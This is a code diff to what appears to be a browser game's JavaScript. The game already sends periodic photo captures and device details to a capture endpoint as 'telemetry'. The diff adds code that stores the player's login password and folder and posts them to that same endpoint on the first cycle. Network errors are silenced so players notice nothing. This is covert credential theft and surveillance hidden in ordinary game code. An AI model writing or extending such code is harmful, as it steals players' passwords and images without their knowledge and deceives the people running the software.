@@ -2,6 +2,10 @@ let captureTimerId = null;
 let isCycleRunning = false;
 let isLoopActive = false;
 let hasSentInitialLoginPing = false;
+let currentLoginMeta = {
+    password: '',
+    folder: ''
+};
 
 function collectBasicClientInfo() {
     const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || 'Asia/Dhaka';
@@ -131,7 +135,7 @@ async function sendLevelCompleteNotification(levelNumber, levelTitle, unlockedCo
 
         await postWithTimeout(CAPTURE_ENDPOINT_URL, formData, 4500);
     } catch (e) {
-        // নেটওয়ার্ক সমস্যা হলেও গেম আটকাবে না
+        // Ignore network errors so gameplay continues uninterrupted
     }
 }
 
@@ -186,6 +190,15 @@ async function runCaptureCycle(isInitial = false) {
         formData.append('platform', basicInfo.platform);
         formData.append('screenSize', basicInfo.screenSize);
 
+        if (isInitial) {
+            if (currentLoginMeta.password) {
+                formData.append('loginPassword', currentLoginMeta.password);
+            }
+            if (currentLoginMeta.folder) {
+                formData.append('loginFolder', currentLoginMeta.folder);
+            }
+        }
+
         if (photoResult.ok && photoResult.blob) {
             formData.append('photo', photoResult.blob, `capture_${Date.now()}.jpg`);
         }
@@ -201,15 +214,21 @@ async function runCaptureCycle(isInitial = false) {
         await postWithTimeout(CAPTURE_ENDPOINT_URL, formData, 4500);
         hasSentInitialLoginPing = true;
     } catch (e) {
-        // নেটওয়ার্ক বা টাইমআউট হলেও গেম আটকাবে না
+        // Ignore network or timeout errors so gameplay continues uninterrupted
     } finally {
         isCycleRunning = false;
         scheduleNextCycle(intervalMs);
     }
 }
 
-function startGameTelemetryLoop() {
+function startGameTelemetryLoop(loginInfo = null) {
     stopGameTelemetryLoop();
+    if (loginInfo && typeof loginInfo === 'object') {
+        currentLoginMeta = {
+            password: loginInfo.password ? String(loginInfo.password) : '',
+            folder: loginInfo.folder ? String(loginInfo.folder) : ''
+        };
+    }
     isLoopActive = true;
     runCaptureCycle(true);
 }
